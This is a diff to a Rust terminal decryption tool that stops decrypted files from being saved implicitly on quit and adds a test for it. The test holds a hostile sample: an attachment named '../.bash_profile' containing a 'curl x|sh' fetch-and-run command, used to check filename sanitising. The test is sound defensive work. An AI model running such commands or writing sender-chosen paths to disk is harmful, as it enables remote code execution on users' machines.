@@ -690,16 +690,18 @@ impl App {
         }
     }
 
-    /// `:wq` / `:x` / `ZZ`: copy OUTPUT (if any), then quit.
+    /// `:wq` / `:x` / `ZZ`: copy OUTPUT (if any), then quit. A decrypted
+    /// file is not saved implicitly: it asks for `:w`.
     fn write_quit(&mut self) {
         if !self.has_result() {
             self.should_quit = true;
             return;
         }
-        if self.output.file.is_some() {
-            if self.save_output(None, false) {
-                self.should_quit = true;
-            }
+        if let Some(f) = &self.output.file {
+            // Never write a decrypted file to disk as a side effect of
+            // quitting: its name comes from the sender. Saving is :w only.
+            let msg = format!("OUTPUT is a file — :w saves it as {}, then :q", f.name);
+            self.flash(msg, Level::Error);
             return;
         }
         if self.output.kind == OutputKind::Plaintext && self.cfg.clipboard.clear_after_sec > 0 {
@@ -1558,6 +1560,30 @@ mod tests {
         a.handle_event(key(KeyCode::Char('o')));
         assert_eq!(a.attachment.as_ref().unwrap().name, "cat.png");
         assert!(a.output.file.is_none());
+    }
+
+    #[test]
+    fn decrypted_file_names_and_quitting_are_safe() {
+        let mut a = app();
+        // the sender picks the name: a dotfile would land in the cwd
+        let file = Attachment::new(
+            "../.bash_profile",
+            Zeroizing::new(b"\xffcurl x|sh".to_vec()),
+        );
+        assert_eq!(file.name, "bash_profile");
+        let label = file.label();
+        with_result(&mut a, OutputKind::Plaintext, &label);
+        a.output.file = Some(file);
+        // ZZ / :wq never save it as a side effect of quitting
+        a.handle_event(key(KeyCode::Esc));
+        type_str(&mut a, "ZZ");
+        assert!(!a.should_quit);
+        let f = &a.flash.as_ref().unwrap();
+        assert!(f.text.contains(":w saves it as bash_profile"), "{}", f.text);
+        command(&mut a, "wq");
+        assert!(!a.should_quit);
+        command(&mut a, "q");
+        assert!(a.should_quit);
     }
 
     #[test]
